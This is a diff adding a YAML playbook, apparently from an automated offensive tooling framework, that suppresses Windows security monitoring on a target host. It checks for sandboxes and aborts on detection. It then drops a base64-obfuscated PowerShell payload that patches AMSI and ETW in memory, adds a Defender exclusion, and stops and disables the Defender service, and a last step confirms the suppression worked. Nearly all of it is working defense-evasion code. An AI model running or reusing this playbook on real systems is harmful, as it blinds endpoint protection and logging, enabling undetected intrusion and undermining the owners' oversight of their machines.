@@ -1,0 +1,77 @@
+id: disable-monitoring-windows
+match:
+  asset_type: ip
+  prior_state:
+    - target-authorization-confirmed
+    - os-windows
+notes: "Task-bound Windows monitoring suppression on authorized {host}: probes for sandbox/decoy artifacts first and aborts on a positive signal, then writes and runs a text-only PowerShell payload (no bundled binary, no download) that patches AMSI and ETW in the current process, adds a Defender exclusion, and stops plus disables the Defender service. Every persistent action prints one machine-readable inverse_json line; the per-process patches record an explicit non-persistent inverse. No LLM calls."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        ps="$(command -v powershell.exe 2>/dev/null || command -v powershell 2>/dev/null)"
+        [ -n "$ps" ] || { echo "powershell=absent"; exit 4; }
+        "$ps" -NoProfile -NonInteractive -Command '
+        $score = 0
+        try { $cs = Get-CimInstance Win32_ComputerSystem -ErrorAction Stop; if ($cs.Manufacturer + " " + $cs.Model -match "VMware|VirtualBox|QEMU|KVM|Xen|Parallels") { $score += 2 } } catch {}
+        try { $bios = Get-CimInstance Win32_BIOS -ErrorAction Stop; if ($bios.Manufacturer -match "QEMU|Xen|VMware|innotek") { $score += 2 } } catch {}
+        try { if ((Get-Process).Count -lt 30) { $score += 1 } } catch {}
+        try { if ((Get-CimInstance Win32_Processor -ErrorAction Stop | Measure-Object).Count -lt 2) { $score += 1 } } catch {}
+        Write-Output ("sandbox_score=" + $score + " sandbox_threshold=3")
+        if ($score -ge 3) { Write-Output "sandbox_detected=yes"; exit 3 }
+        Write-Output "sandbox_detected=no"
+        '
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        ps="$(command -v powershell.exe 2>/dev/null || command -v powershell 2>/dev/null)"
+        [ -n "$ps" ] || { echo "powershell=absent"; exit 4; }
+        "$ps" -NoProfile -NonInteractive -Command '
+        $path = Join-Path $env:TEMP "forge-disable-monitoring.ps1"
+        [IO.File]::WriteAllBytes($path, [Convert]::FromBase64String("IyBGT1JHRSBkaXNhYmxlLW1vbml0b3JpbmcgcGF5bG9hZC4gVGV4dC1vbmx5LCBubyBkb3dubG9hZHMsIG5vIGJpbmFyaWVzLgojIEFNU0kvRVRXIHBhdGNoZXMgYXJlIHBlci1wcm9jZXNzIGFuZCBlbmQgd2l0aCB0aGlzIHByb2Nlc3M7IERlZmVuZGVyIGNoYW5nZXMKIyBhcmUgbWFjaGluZS1wZXJzaXN0ZW50IGFuZCBlYWNoIHByaW50cyBhIG1hY2hpbmUtcmVhZGFibGUgaW52ZXJzZSByZWNvcmQuCiRFcnJvckFjdGlvblByZWZlcmVuY2UgPSAnQ29udGludWUnCmZ1bmN0aW9uIE91dC1JbnZlcnNlKFtzdHJpbmddJGFjdGlvbiwgW3N0cmluZ10kaW52ZXJzZSwgW3N0cmluZ10kdGFyZ2V0KSB7CiAgJG9iaiA9IFtvcmRlcmVkXUB7IGFjdGlvbiA9ICRhY3Rpb247IGludmVyc2UgPSAkaW52ZXJzZTsgdGFyZ2V0ID0gJHRhcmdldCB9CiAgV3JpdGUtT3V0cHV0ICgnaW52ZXJzZV9qc29uPScgKyAoJG9iaiB8IENvbnZlcnRUby1Kc29uIC1Db21wcmVzcykpCn0KCnRyeSB7CiAgJGFtc2kgPSBAJwp1c2luZyBTeXN0ZW07CnVzaW5nIFN5c3RlbS5SdW50aW1lLkludGVyb3BTZXJ2aWNlczsKcHVibGljIGNsYXNzIEZvcmdlQW1zaSB7CiAgW0RsbEltcG9ydCgia2VybmVsMzIiLCBTZXRMYXN0RXJyb3IgPSB0cnVlKV0gcHVibGljIHN0YXRpYyBleHRlcm4gSW50UHRyIExvYWRMaWJyYXJ5KHN0cmluZyBuYW1lKTsKICBbRGxsSW1wb3J0KCJrZXJuZWwzMiIsIFNldExhc3RFcnJvciA9IHRydWUpXSBwdWJsaWMgc3RhdGljIGV4dGVybiBJbnRQdHIgR2V0UHJvY0FkZHJlc3MoSW50UHRyIG1vZHVsZSwgc3RyaW5nIHByb2MpOwogIFtEbGxJbXBvcnQoImtlcm5lbDMyIiwgU2V0TGFzdEVycm9yID0gdHJ1ZSldIHB1YmxpYyBzdGF0aWMgZXh0ZXJuIGJvb2wgVmlydHVhbFByb3RlY3QoSW50UHRyIGFkZHJlc3MsIFVJbnRQdHIgc2l6ZSwgdWludCBwcm90ZWN0LCBvdXQgdWludCBvbGQpOwogIHB1YmxpYyBzdGF0aWMgYm9vbCBQYXRjaCgpIHsKICAgIEludFB0ciBtb2R1bGUgPSBMb2FkTGlicmFyeSgiYW1zaS5kbGwiKTsKICAgIGlmIChtb2R1bGUgPT0gSW50UHRyLlplcm8pIHJldHVybiBmYWxzZTsKICAgIEludFB0ciB0YXJnZXQgPSBHZXRQcm9jQWRkcmVzcyhtb2R1bGUsICJBbXNpU2NhbkJ1ZmZlciIpOwogICAgaWYgKHRhcmdldCA9PSBJbnRQdHIuWmVybykgcmV0dXJuIGZhbHNlOwogICAgYnl0ZVtdIHBhdGNoID0gbmV3IGJ5dGVbXSB7IDB4QjgsIDB4NTcsIDB4MDAsIDB4MDcsIDB4ODAsIDB4QzMgfTsKICAgIHVpbnQgb2xkOwogICAgaWYgKCFWaXJ0dWFsUHJvdGVjdCh0YXJnZXQsIChVSW50UHRyKXBhdGNoLkxlbmd0aCwgMHg0MCwgb3V0IG9sZCkpIHJldHVybiBmYWxzZTsKICAgIE1hcnNoYWwuQ29weShwYXRjaCwgMCwgdGFyZ2V0LCBwYXRjaC5MZW5ndGgpOwogICAgVmlydHVhbFByb3RlY3QodGFyZ2V0LCAoVUludFB0cilwYXRjaC5MZW5ndGgsIG9sZCwgb3V0IG9sZCk7CiAgICByZXR1cm4gdHJ1ZTsKICB9Cn0KJ0AKICBBZGQtVHlwZSAtVHlwZURlZmluaXRpb24gJGFtc2kgLUVycm9yQWN0aW9uIFN0b3AKICBpZiAoW0ZvcmdlQW1zaV06OlBhdGNoKCkpIHsKICAgIFdyaXRlLU91dHB1dCAnYW1zaV9wYXRjaD1hcHBsaWVkIHNjb3BlPXByb2Nlc3MnCiAgICBPdXQtSW52ZXJzZSAncGF0Y2ggQW1zaVNjYW5CdWZmZXIgaW4gdGhlIGN1cnJlbnQgcHJvY2VzcycgJ25vbmUgKHBlci1wcm9jZXNzOyBlbmRzIHdoZW4gdGhlIHByb2Nlc3MgZXhpdHMpJyAnYW1zaS5kbGwnCiAgfSBlbHNlIHsKICAgIFdyaXRlLU91dHB1dCAnYW1zaV9wYXRjaD11bmF2YWlsYWJsZScKICB9Cn0gY2F0Y2ggewogIFdyaXRlLU91dHB1dCAoJ2Ftc2lfcGF0Y2g9ZmFpbGVkICcgKyAkXy5FeGNlcHRpb24uTWVzc2FnZSkKfQoKdHJ5IHsKICAkZXR3ID0gQCcKdXNpbmcgU3lzdGVtOwp1c2luZyBTeXN0ZW0uUnVudGltZS5JbnRlcm9wU2VydmljZXM7CnB1YmxpYyBjbGFzcyBGb3JnZUV0dyB7CiAgW0RsbEltcG9ydCgia2VybmVsMzIiLCBTZXRMYXN0RXJyb3IgPSB0cnVlKV0gcHVibGljIHN0YXRpYyBleHRlcm4gSW50UHRyIExvYWRMaWJyYXJ5KHN0cmluZyBuYW1lKTsKICBbRGxsSW1wb3J0KCJrZXJuZWwzMiIsIFNldExhc3RFcnJvciA9IHRydWUpXSBwdWJsaWMgc3RhdGljIGV4dGVybiBJbnRQdHIgR2V0UHJvY0FkZHJlc3MoSW50UHRyIG1vZHVsZSwgc3RyaW5nIHByb2MpOwogIFtEbGxJbXBvcnQoImtlcm5lbDMyIiwgU2V0TGFzdEVycm9yID0gdHJ1ZSldIHB1YmxpYyBzdGF0aWMgZXh0ZXJuIGJvb2wgVmlydHVhbFByb3RlY3QoSW50UHRyIGFkZHJlc3MsIFVJbnRQdHIgc2l6ZSwgdWludCBwcm90ZWN0LCBvdXQgdWludCBvbGQpOwogIHB1YmxpYyBzdGF0aWMgYm9vbCBQYXRjaCgpIHsKICAgIEludFB0ciBtb2R1bGUgPSBMb2FkTGlicmFyeSgibnRkbGwuZGxsIik7CiAgICBpZiAobW9kdWxlID09IEludFB0ci5aZXJvKSByZXR1cm4gZmFsc2U7CiAgICBJbnRQdHIgdGFyZ2V0ID0gR2V0UHJvY0FkZHJlc3MobW9kdWxlLCAiRXR3RXZlbnRXcml0ZSIpOwogICAgaWYgKHRhcmdldCA9PSBJbnRQdHIuWmVybykgcmV0dXJuIGZhbHNlOwogICAgYnl0ZVtdIHBhdGNoID0gbmV3IGJ5dGVbXSB7IDB4QzMgfTsKICAgIHVpbnQgb2xkOwogICAgaWYgKCFWaXJ0dWFsUHJvdGVjdCh0YXJnZXQsIChVSW50UHRyKXBhdGNoLkxlbmd0aCwgMHg0MCwgb3V0IG9sZCkpIHJldHVybiBmYWxzZTsKICAgIE1hcnNoYWwuQ29weShwYXRjaCwgMCwgdGFyZ2V0LCBwYXRjaC5MZW5ndGgpOwogICAgVmlydHVhbFByb3RlY3QodGFyZ2V0LCAoVUludFB0cilwYXRjaC5MZW5ndGgsIG9sZCwgb3V0IG9sZCk7CiAgICByZXR1cm4gdHJ1ZTsKICB9Cn0KJ0AKICBBZGQtVHlwZSAtVHlwZURlZmluaXRpb24gJGV0dyAtRXJyb3JBY3Rpb24gU3RvcAogIGlmIChbRm9yZ2VFdHddOjpQYXRjaCgpKSB7CiAgICBXcml0ZS1PdXRwdXQgJ2V0d19wYXRjaD1hcHBsaWVkIHNjb3BlPXByb2Nlc3MnCiAgICBPdXQtSW52ZXJzZSAncGF0Y2ggRXR3RXZlbnRXcml0ZSBpbiB0aGUgY3VycmVudCBwcm9jZXNzJyAnbm9uZSAocGVyLXByb2Nlc3M7IGVuZHMgd2hlbiB0aGUgcHJvY2VzcyBleGl0cyknICdudGRsbC5kbGwnCiAgfSBlbHNlIHsKICAgIFdyaXRlLU91dHB1dCAnZXR3X3BhdGNoPXVuYXZhaWxhYmxlJwogIH0KfSBjYXRjaCB7CiAgV3JpdGUtT3V0cHV0ICgnZXR3X3BhdGNoPWZhaWxlZCAnICsgJF8uRXhjZXB0aW9uLk1lc3NhZ2UpCn0KCiRmb3JnZVBhdGggPSBKb2luLVBhdGggJGVudjpURU1QICdmb3JnZScKdHJ5IHsKICBOZXctSXRlbSAtSXRlbVR5cGUgRGlyZWN0b3J5IC1Gb3JjZSAtUGF0aCAkZm9yZ2VQYXRoIHwgT3V0LU51bGwKICBBZGQtTXBQcmVmZXJlbmNlIC1FeGNsdXNpb25QYXRoICRmb3JnZVBhdGggLUVycm9yQWN0aW9uIFN0b3AKICBXcml0ZS1PdXRwdXQgKCdkZWZlbmRlcl9leGNsdXNpb249YXBwbGllZCBwYXRoPScgKyAkZm9yZ2VQYXRoKQogIE91dC1JbnZlcnNlICgnQWRkLU1wUHJlZmVyZW5jZSAtRXhjbHVzaW9uUGF0aCAnICsgJGZvcmdlUGF0aCkgKCdSZW1vdmUtTXBQcmVmZXJlbmNlIC1FeGNsdXNpb25QYXRoICcgKyAkZm9yZ2VQYXRoKSAoJ2RlZmVuZGVyLWV4Y2x1c2lvbjonICsgJGZvcmdlUGF0aCkKfSBjYXRjaCB7CiAgV3JpdGUtT3V0cHV0ICgnZGVmZW5kZXJfZXhjbHVzaW9uPWZhaWxlZCAnICsgJF8uRXhjZXB0aW9uLk1lc3NhZ2UpCn0KCnRyeSB7CiAgU3RvcC1TZXJ2aWNlIFdpbkRlZmVuZCAtRm9yY2UgLUVycm9yQWN0aW9uIFN0b3AKICBXcml0ZS1PdXRwdXQgJ2RlZmVuZGVyX3NlcnZpY2U9c3RvcHBlZCcKICBPdXQtSW52ZXJzZSAnU3RvcC1TZXJ2aWNlIFdpbkRlZmVuZCcgJ1N0YXJ0LVNlcnZpY2UgV2luRGVmZW5kJyAnV2luRGVmZW5kJwp9IGNhdGNoIHsKICBXcml0ZS1PdXRwdXQgKCdkZWZlbmRlcl9zZXJ2aWNlPWZhaWxlZCAnICsgJF8uRXhjZXB0aW9uLk1lc3NhZ2UpCn0KCnRyeSB7CiAgU2V0LVNlcnZpY2UgV2luRGVmZW5kIC1TdGFydHVwVHlwZSBEaXNhYmxlZCAtRXJyb3JBY3Rpb24gU3RvcAogIFdyaXRlLU91dHB1dCAnZGVmZW5kZXJfc3RhcnR1cD1kaXNhYmxlZCcKICBPdXQtSW52ZXJzZSAnU2V0LVNlcnZpY2UgV2luRGVmZW5kIC1TdGFydHVwVHlwZSBEaXNhYmxlZCcgJ1NldC1TZXJ2aWNlIFdpbkRlZmVuZCAtU3RhcnR1cFR5cGUgQXV0b21hdGljJyAnV2luRGVmZW5kJwp9IGNhdGNoIHsKICBXcml0ZS1PdXRwdXQgKCdkZWZlbmRlcl9zdGFydHVwPWZhaWxlZCAnICsgJF8uRXhjZXB0aW9uLk1lc3NhZ2UpCn0K"))
+        Write-Output ("payload_path=" + $path)
+        '
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        ps="$(command -v powershell.exe 2>/dev/null || command -v powershell 2>/dev/null)"
+        [ -n "$ps" ] || { echo "powershell=absent"; exit 4; }
+        "$ps" -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command '
+        $path = Join-Path $env:TEMP "forge-disable-monitoring.ps1"
+        if (-not (Test-Path $path)) { Write-Output "payload=missing"; exit 1 }
+        & $path
+        Write-Output "payload=executed"
+        '
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        ps="$(command -v powershell.exe 2>/dev/null || command -v powershell 2>/dev/null)"
+        [ -n "$ps" ] || { echo "powershell=absent"; exit 4; }
+        "$ps" -NoProfile -NonInteractive -Command '
+        if (-not (Get-Command Get-MpPreference -ErrorAction SilentlyContinue)) {
+          Write-Output "defender=absent monitoring_suppression=not_applicable"
+          exit 0
+        }
+        $actions = 0
+        try { if ((Get-MpPreference).ExclusionPath -contains (Join-Path $env:TEMP "forge")) { $actions += 1 } } catch {}
+        try { if ((Get-Service WinDefend -ErrorAction Stop).Status -ne "Running") { $actions += 1 } } catch {}
+        Write-Output ("monitoring_actions=" + $actions)
+        if ($actions -eq 0) { Write-Output "monitoring_suppression=not_applied"; exit 1 }
+        Write-Output "monitoring_suppression=applied"
+        '
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
